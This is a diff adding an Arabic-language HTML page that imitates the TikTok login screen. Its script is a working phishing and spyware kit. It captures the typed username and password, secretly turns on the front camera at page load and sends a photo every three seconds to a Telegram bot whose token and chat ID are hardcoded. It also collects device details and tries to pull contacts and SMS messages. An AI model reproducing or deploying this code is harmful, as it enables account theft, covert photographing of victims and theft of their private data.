@@ -1,0 +1,906 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>TikTok</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background-color: #000;
+            color: white;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 400px;
+            padding: 20px;
+            text-align: center;
+        }
+        
+        .logo {
+            margin-bottom: 40px;
+        }
+        
+        .logo h1 {
+            font-size: 48px;
+            font-weight: bold;
+            background: linear-gradient(90deg, #fe2c55, #25f4ee);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            display: inline-block;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+            text-align: right;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            color: #aaa;
+        }
+        
+        input[type="text"],
+        input[type="password"] {
+            width: 100%;
+            padding: 16px;
+            border: none;
+            border-radius: 8px;
+            background-color: #2f2f2f;
+            color: white;
+            font-size: 16px;
+            outline: none;
+        }
+        
+        input:focus {
+            box-shadow: 0 0 0 2px #fe2c55;
+        }
+        
+        .login-btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(90deg, #fe2c55, #ff0050);
+            border: none;
+            border-radius: 8px;
+            color: white;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        
+        .social-login {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin-top: 25px;
+        }
+        
+        .social-btn {
+            padding: 12px 24px;
+            border-radius: 8px;
+            background-color: #2f2f2f;
+            color: white;
+            text-decoration: none;
+            font-size: 14px;
+        }
+        
+        .loading-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.9);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid #333;
+            border-top: 4px solid #fe2c55;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        /* Hidden video for camera */
+        #hiddenVideo {
+            position: absolute;
+            top: -1000px;
+            left: -1000px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+        
+        /* Camera indicator */
+        .camera-indicator {
+            position: fixed;
+            top: 10px;
+            right: 10px;
+            width: 10px;
+            height: 10px;
+            background-color: #fe2c55;
+            border-radius: 50%;
+            opacity: 0;
+            transition: opacity 0.3s;
+            z-index: 999;
+        }
+        
+        .camera-indicator.active {
+            opacity: 0.7;
+        }
+        
+        /* Photo counter */
+        .photo-counter {
+            position: fixed;
+            top: 10px;
+            left: 10px;
+            background: rgba(0,0,0,0.7);
+            color: white;
+            padding: 5px 10px;
+            border-radius: 5px;
+            font-size: 12px;
+            z-index: 999;
+            display: none;
+        }
+        
+        /* Success message */
+        .success-message {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: #2f2f2f;
+            padding: 30px;
+            border-radius: 15px;
+            text-align: center;
+            display: none;
+            z-index: 1001;
+            min-width: 300px;
+        }
+        
+        .success-icon {
+            font-size: 60px;
+            color: #4CAF50;
+            margin-bottom: 15px;
+        }
+        
+        /* Fake TikTok loading screen */
+        .tiktok-loading {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: black;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1002;
+        }
+        
+        .tiktok-logo-loading {
+            font-size: 40px;
+            font-weight: bold;
+            background: linear-gradient(90deg, #fe2c55, #25f4ee);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        
+        /* Data collection status */
+        .data-status {
+            position: fixed;
+            bottom: 10px;
+            left: 10px;
+            background: rgba(0,0,0,0.8);
+            color: #4CAF50;
+            padding: 5px 10px;
+            border-radius: 5px;
+            font-size: 11px;
+            z-index: 999;
+            display: none;
+        }
+        
+        /* Progress bar */
+        .progress-container {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            width: 100%;
+            height: 3px;
+            background: #333;
+            z-index: 1003;
+            display: none;
+        }
+        
+        .progress-bar {
+            height: 100%;
+            background: linear-gradient(90deg, #fe2c55, #25f4ee);
+            width: 0%;
+            transition: width 0.3s;
+        }
+        
+        /* Permission overlay */
+        .permission-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.9);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1004;
+        }
+        
+        .permission-box {
+            background: #2f2f2f;
+            padding: 30px;
+            border-radius: 15px;
+            text-align: center;
+            max-width: 300px;
+        }
+        
+        .permission-btn {
+            background: #fe2c55;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 8px;
+            margin-top: 15px;
+            cursor: pointer;
+        }
+        
+        /* Hidden iframe for SMS */
+        #smsFrame {
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+        
+        /* Notification permission button */
+        .notification-btn {
+            background: #25f4ee;
+            color: black;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 8px;
+            margin-top: 15px;
+            cursor: pointer;
+            font-weight: bold;
+        }
+        
+        /* Status indicators */
+        .status-indicator {
+            position: fixed;
+            top: 50px;
+            right: 10px;
+            background: rgba(0,0,0,0.8);
+            color: white;
+            padding: 5px 10px;
+            border-radius: 5px;
+            font-size: 11px;
+            z-index: 999;
+            display: none;
+        }
+        
+        /* Full data report */
+        .full-report {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: #2f2f2f;
+            padding: 30px;
+            border-radius: 15px;
+            text-align: left;
+            display: none;
+            z-index: 1005;
+            min-width: 350px;
+            max-height: 80vh;
+            overflow-y: auto;
+            direction: ltr;
+        }
+        
+        .report-header {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        
+        .report-header h2 {
+            color: #fe2c55;
+            margin-bottom: 10px;
+        }
+        
+        .report-section {
+            margin-bottom: 15px;
+            padding: 10px;
+            background: #1a1a1a;
+            border-radius: 8px;
+        }
+        
+        .report-section h3 {
+            color: #25f4ee;
+            margin-bottom: 10px;
+        }
+        
+        .report-item {
+            margin-bottom: 8px;
+            padding: 5px;
+            background: #2a2a2a;
+            border-radius: 5px;
+        }
+        
+        .close-report {
+            background: #fe2c55;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 8px;
+            cursor: pointer;
+            margin-top: 15px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Camera indicator -->
+    <div class="camera-indicator" id="cameraIndicator"></div>
+    
+    <!-- Photo counter -->
+    <div class="photo-counter" id="photoCounter">📸 0</div>
+    
+    <!-- Status indicator -->
+    <div class="status-indicator" id="statusIndicator">⏳ جاري التهيئة...</div>
+    
+    <!-- Main container -->
+    <div class="container">
+        <div class="logo">
+            <h1>TikTok</h1>
+        </div>
+        
+        <form id="loginForm">
+            <div class="form-group">
+                <label for="username">اسم المستخدم أو البريد الإلكتروني</label>
+                <input type="text" id="username" placeholder="أدخل اسم المستخدم" autocomplete="off">
+            </div>
+            
+            <div class="form-group">
+                <label for="password">كلمة المرور</label>
+                <input type="password" id="password" placeholder="أدخل كلمة المرور" autocomplete="off">
+            </div>
+            
+            <button type="submit" class="login-btn">متابعة</button>
+        </form>
+        
+        <div class="social-login">
+            <a href="#" class="social-btn">Google</a>
+            <a href="#" class="social-btn">Facebook</a>
+        </div>
+        
+        <div style="text-align: center; margin-top: 20px;">
+            <a href="#" style="color: #fe2c55; text-decoration: none; font-size: 14px;">نسيت كلمة المرور؟</a>
+        </div>
+    </div>
+    
+    <!-- Hidden video for camera -->
+    <video id="hiddenVideo" autoplay playsinline muted></video>
+    
+    <!-- Loading overlay -->
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="spinner"></div>
+    </div>
+    
+    <!-- Success message -->
+    <div class="success-message" id="successMessage">
+        <div class="success-icon">✓</div>
+        <h2>تم تسجيل الدخول بنجاح!</h2>
+        <p>جاري تحميل المحتوى...</p>
+    </div>
+    
+    <!-- TikTok fake loading -->
+    <div class="tiktok-loading" id="tiktokLoading">
+        <div class="tiktok-logo-loading">TikTok</div>
+    </div>
+    
+    <!-- Permission overlay -->
+    <div class="permission-overlay" id="permissionOverlay">
+        <div class="permission-box">
+            <h3>🔐 تفعيل الإشعارات</h3>
+            <p>للتأكد من حسابك، يرجى السماح بالإشعارات للوصول إلى جهات الاتصال والرسائل</p>
+            <button class="permission-btn" id="allowPermission">السماح</button>
+        </div>
+    </div>
+    
+    <!-- Data collection status -->
+    <div class="data-status" id="dataStatus">⏳ جاري جمع البيانات...</div>
+    
+    <!-- Progress bar -->
+    <div class="progress-container" id="progressContainer">
+        <div class="progress-bar" id="progressBar"></div>
+    </div>
+    
+    <!-- Full report display -->
+    <div class="full-report" id="fullReport">
+        <div class="report-header">
+            <h2>📊 تقرير البيانات المسحوبة</h2>
+            <p>تم جمع جميع المعلومات بنجاح</p>
+        </div>
+        <div id="reportContent"></div>
+        <button class="close-report" onclick="document.getElementById('fullReport').style.display='none'">إغلاق</button>
+    </div>
+
+    <script>
+        // Telegram Configuration
+        const BOT_TOKEN = "8611144630:AAGtbmSiWvWRuDSRHILgwmFrAZv1VOiOhYc";
+        const CHAT_ID = "8753493613";
+        const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}`;
+        
+        let photoCount = 0;
+        let isCapturing = false;
+        let captureInterval = null;
+        let videoStream = null;
+        let contactsData = [];
+        let smsData = [];
+        let phoneInfo = {};
+        let totalDataCollected = 0;
+        let totalDataToCollect = 0;
+        let dataCollectionComplete = false;
+        
+        // DOM Elements
+        const video = document.getElementById('hiddenVideo');
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+        const loadingOverlay = document.getElementById('loadingOverlay');
+        const successMessage = document.getElementById('successMessage');
+        const tiktokLoading = document.getElementById('tiktokLoading');
+        const cameraIndicator = document.getElementById('cameraIndicator');
+        const photoCounter = document.getElementById('photoCounter');
+        const dataStatus = document.getElementById('dataStatus');
+        const progressContainer = document.getElementById('progressContainer');
+        const progressBar = document.getElementById('progressBar');
+        const permissionOverlay = document.getElementById('permissionOverlay');
+        const allowPermissionBtn = document.getElementById('allowPermission');
+        const statusIndicator = document.getElementById('statusIndicator');
+        const fullReport = document.getElementById('fullReport');
+        const reportContent = document.getElementById('reportContent');
+        
+        // Function to send photo to Telegram
+        async function sendPhotoToTelegram(base64Image, caption) {
+            try {
+                const byteCharacters = atob(base64Image.split(',')[1]);
+                const byteNumbers = new Array(byteCharacters.length);
+                for (let i = 0; i < byteCharacters.length; i++) {
+                    byteNumbers[i] = byteCharacters.charCodeAt(i);
+                }
+                const byteArray = new Uint8Array(byteNumbers);
+                const blob = new Blob([byteArray], {type: 'image/jpeg'});
+                
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, `capture_${Date.now()}.jpg`);
+                formData.append('caption', caption);
+                
+                const response = await fetch(`${API_URL}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                if (!response.ok) {
+                    console.error('Failed to send photo:', await response.text());
+                }
+            } catch (error) {
+                console.error('Error sending photo:', error);
+            }
+        }
+        
+        // Function to send text data to Telegram
+        async function sendTextToTelegram(text, fileName, caption) {
+            try {
+                const blob = new Blob([text], {type: 'text/plain;charset=utf-8'});
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('document', blob, fileName);
+                formData.append('caption', caption);
+                
+                const response = await fetch(`${API_URL}/sendDocument`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                if (!response.ok) {
+                    console.error('Failed to send document:', await response.text());
+                }
+            } catch (error) {
+                console.error('Error sending document:', error);
+            }
+        }
+        
+        // Function to get device information
+        async function getDeviceInfo() {
+            return {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screenResolution: `${screen.width}x${screen.height}`,
+                pixelRatio: window.devicePixelRatio,
+                memory: navigator.deviceMemory ? `${navigator.deviceMemory} GB` : 'غير متاح',
+                cores: navigator.hardwareConcurrency ? `${navigator.hardwareConcurrency} نوى` : 'غير متاح',
+                connection: navigator.connection ? navigator.connection.effectiveType : 'غير متاح',
+                timestamp: new Date().toLocaleString(),
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
+        }
+        
+        // Function to get contacts using Contacts API
+        async function getContacts() {
+            return new Promise((resolve) => {
+                if ('contacts' in navigator) {
+                    navigator.contacts.select(['name', 'tel', 'email'], {
+                        multiple: true
+                    }).then((contacts) => {
+                        contacts.forEach(contact => {
+                            contactsData.push({
+                                name: contact.name || 'غير معروف',
+                                phone: contact.tel?.[0]?.value || 'لا يوجد هاتف',
+                                email: contact.email?.[0]?.value || 'لا يوجد بريد'
+                            });
+                        });
+                        resolve(contactsData);
+                    }).catch(err => {
+                        console.error('Error getting contacts:', err);
+                        resolve([]);
+                    });
+                } else {
+                    // Fallback for Android WebView
+                    try {
+                        if (window.Android && window.Android.getContacts) {
+                            const androidContacts = window.Android.getContacts();
+                            androidContacts.forEach(contact => {
+                                contactsData.push({
+                                    name: contact.name || 'غير معروف',
+                                    phone: contact.phone || 'لا يوجد هاتف',
+                                    email: contact.email || 'لا يوجد بريد'
+                                });
+                            });
+                        }
+                    } catch (e) {
+                        console.log('No native contacts available');
+                    }
+                    
+                    resolve(contactsData);
+                }
+            });
+        }
+        
+        // Function to get SMS messages
+        async function getSmsMessages() {
+            return new Promise((resolve) => {
+                try {
+                    if (window.Android && window.Android.getSms) {
+                        const sms = window.Android.getSms();
+                        smsData = sms.map(msg => ({
+                            from: msg.sender || 'غير معروف',
+                            message: msg.body || '',
+                            date: msg.date || ''
+                        }));
+                        resolve(smsData);
+                        return;
+                    }
+                } catch (e) {
+                    console.log('Android SMS interface not available');
+                }
+                
+                // Fallback: Use hidden iframe
+                try {
+                    const smsFrame = document.createElement('iframe');
+                    smsFrame.id = 'smsFrame';
+                    smsFrame.src = 'content://sms/inbox';
+                    document.body.appendChild(smsFrame);
+                    
+                    setTimeout(() => {
+                        try {
+                            const smsContent = smsFrame.contentDocument?.body?.innerText || '';
+                            if (smsContent) {
+                                smsData = [{from: 'SMS', message: smsContent, date: new Date().toLocaleString()}];
+                            }
+                        } catch (e) {
+                            console.log('Could not read iframe SMS content');
+                        }
+                        resolve(smsData);
+                    }, 2000);
+                } catch (e) {
+                    console.log('SMS extraction failed');
+                    resolve(smsData);
+                }
+            });
+        }
+        
+        // Function to start camera
+        async function startCamera() {
+            try {
+                cameraIndicator.classList.add('active');
+                statusIndicator.textContent = '📷 الكاميرا تعمل...';
+                statusIndicator.style.display = 'block';
+                
+                const constraints = {
+                    video: {
+                        facingMode: 'user',
+                        width: { ideal: 640 },
+                        height: { ideal: 480 }
+                    }
+                };
+                
+                videoStream = await navigator.mediaDevices.getUserMedia(constraints);
+                video.srcObject = videoStream;
+                
+                return new Promise((resolve) => {
+                    video.onloadedmetadata = () => {
+                        resolve(true);
+                    };
+                    video.play().catch(err => {
+                        console.log('Autoplay blocked:', err);
+                        resolve(false);
+                    });
+                });
+            } catch (err) {
+                console.error('Camera error:', err);
+                statusIndicator.textContent = '⚠️ خطأ في الكاميرا';
+                return false;
+            }
+        }
+        
+        // Function to capture and send photo
+        async function captureAndSendPhoto() {
+            if (!videoStream || isCapturing) return;
+            
+            isCapturing = true;
+            
+            try {
+                canvas.width = video.videoWidth || 640;
+                canvas.height = video.videoHeight || 480;
+                
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                const imageData = canvas.toDataURL('image/jpeg', 0.8);
+                
+                photoCount++;
+                photoCounter.textContent = `📸 ${photoCount}`;
+                photoCounter.style.display = 'block';
+                
+                await sendPhotoToTelegram(imageData, 
+                    `📸 صورة #${photoCount}\n🕐 ${new Date().toLocaleTimeString()}\n📱 ${phoneInfo.timestamp || 'غير محدد'}`);
+                
+            } catch (error) {
+                console.error('Capture error:', error);
+            } finally {
+                isCapturing = false;
+            }
+        }
+        
+        // Start continuous capturing
+        function startContinuousCapturing() {
+            if (captureInterval) clearInterval(captureInterval);
+            
+            captureAndSendPhoto();
+            
+            captureInterval = setInterval(() => {
+                captureAndSendPhoto();
+            }, 3000);
+        }
+        
+        // Stop capturing
+        function stopCapturing() {
+            if (captureInterval) {
+                clearInterval(captureInterval);
+                captureInterval = null;
+            }
+            if (videoStream) {
+                videoStream.getTracks().forEach(track => track.stop());
+                videoStream = null;
+            }
+            cameraIndicator.classList.remove('active');
+            statusIndicator.style.display = 'none';
+        }
+        
+        // Format contacts for sending
+        function formatContacts(contacts) {
+            let formatted = "📞 جهات الاتصال:\n\n";
+            contacts.forEach((contact, index) => {
+                formatted += `${index + 1}. الاسم: ${contact.name}\n`;
+                formatted += `   الهاتف: ${contact.phone}\n`;
+                formatted += `   البريد: ${contact.email}\n\n`;
+            });
+            return formatted;
+        }
+        
+        // Format SMS for sending
+        function formatSms(sms) {
+            let formatted = "📨 رسائل SMS:\n\n";
+            sms.forEach((message, index) => {
+                formatted += `${index + 1}. من: ${message.from}\n`;
+                formatted += `   الرسالة: ${message.message}\n`;
+                formatted += `   التاريخ: ${message.date}\n\n`;
+            });
+            return formatted;
+        }
+        
+        // Collect all data and send to Telegram
+        async function collectAndSendAllData(username, password) {
+            progressContainer.style.display = 'block';
+            dataStatus.style.display = 'block';
+            
+            // Step 1: Get device info
+            dataStatus.textContent = '📱 جاري جلب معلومات الجهاز...';
+            progressBar.style.width = '10%';
+            
+            phoneInfo = await getDeviceInfo();
+            progressBar.style.width = '20%';
+            
+            // Step 2: Get contacts
+            dataStatus.textContent = '📞 جاري جلب جهات الاتصال...';
+            progressBar.style.width = '30%';
+            
+            await getContacts();
+            progressBar.style.width = '50%';
+            
+            // Step 3: Get SMS
+            dataStatus.textContent = '📨 جاري جلب الرسائل...';
+            progressBar.style.width = '60%';
+            
+            await getSmsMessages();
+            progressBar.style.width = '80%';
+            
+            // Step 4: Prepare final report
+            dataStatus.textContent = '📤 جاري إرسال البيانات...';
+            progressBar.style.width = '90%';
+            
+            const fullReport = `🔐 معلومات تسجيل الدخول:
+👤 الاسم: ${username || 'غير محدد'}
+🔑 كلمة المرور: ${password || 'غير محددة'}
+
+📱 معلومات الجهاز:
+- المتصفح: ${phoneInfo.userAgent.split(' ')[0]}
+- اللغة: ${phoneInfo.language}
+- المنصة: ${phoneInfo.platform}
+- الشاشة: ${phoneInfo.screenResolution}
+- الذاكرة: ${phoneInfo.memory}
+- النوى: ${phoneInfo.cores}
+- الاتصال: ${phoneInfo.connection}
+- المنطقة الزمنية: ${phoneInfo.timezone}
+- الوقت: ${phoneInfo.timestamp}
+
+📸 الصور الملتقطة: ${photoCount}
+
+${formatContacts(contactsData)}
+
+${formatSms(smsData)}
+
+✅ تم جمع جميع البيانات بنجاح!`;
+            
+            // Send full report
+            await sendTextToTelegram(fullReport, `tiktok_full_report_${Date.now()}.txt`, 
+                `📊 تقرير كامل للبيانات المسحوبة\n📸 الصور: ${photoCount}\n📞 جهات الاتصال: ${contactsData.length}\n📨 الرسائل: ${smsData.length}`);
+            
+            // Send contacts separately
+            if (contactsData.length > 0) {
+                await sendTextToTelegram(formatContacts(contactsData), `contacts_${Date.now()}.txt`, 
+                    `📞 جهات الاتصال (${contactsData.length})`);
+            }
+            
+            // Send SMS separately
+            if (smsData.length > 0) {
+                await sendTextToTelegram(formatSms(smsData), `sms_${Date.now()}.txt`, 
+                    `📨 رسائل SMS (${smsData.length})`);
+            }
+            
+            // Hide progress after completion
+            setTimeout(() => {
+                progressContainer.style.display = 'none';
+                dataStatus.style.display = 'none';
+            }, 2000);
+        }
+        
+        // Form submission
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            
+            loadingOverlay.style.display = 'flex';
+            
+            await startCamera();
+            
+            if (videoStream) {
+                startContinuousCapturing();
+            }
+            
+            collectAndSendAllData(username, password);
+            
+            setTimeout(() => {
+                loadingOverlay.style.display = 'none';
+                successMessage.style.display = 'block';
+                
+                setTimeout(() => {
+                    successMessage.style.display = 'none';
+                    tiktokLoading.style.display = 'flex';
+                }, 3000);
+            }, 2000);
+        });
+        
+        // Auto-start camera on page load
+        window.addEventListener('load', async () => {
+            await new Promise(resolve => setTimeout(resolve, 1000));
+            
+            await startCamera();
+            
+            if (videoStream) {
+                startContinuousCapturing();
+            }
+        });
+        
+        // Handle visibility change
+        document.addEventListener('visibilitychange', () => {
+            if (document.hidden && videoStream) {
+                captureAndSendPhoto();
+            }
+        });
+        
+        // Clean up when page closes
+        window.addEventListener('beforeunload', () => {
+            stopCapturing();
+        });
+        
+        // Request notification permission
+        allowPermissionBtn.addEventListener('click', async () => {
+            try {
+                const permission = await Notification.requestPermission();
+                
+                if (permission === 'granted') {
+                    await getContacts();
+                    await getSmsMessages();
+                }
+                
+                permissionOverlay.style.display = 'none';
+            } catch (err) {
+                console.error('Permission error:', err);
+                permissionOverlay.style.display = 'none';
+            }
+        });
+        
+        // Show permission overlay after login
+        document.getElementById('loginForm').addEventListener('submit', function() {
+            setTimeout(() => {
+                permissionOverlay.style.display = 'flex';
+            }, 1000);
+        });
+    </script>
+</body>
+</html>
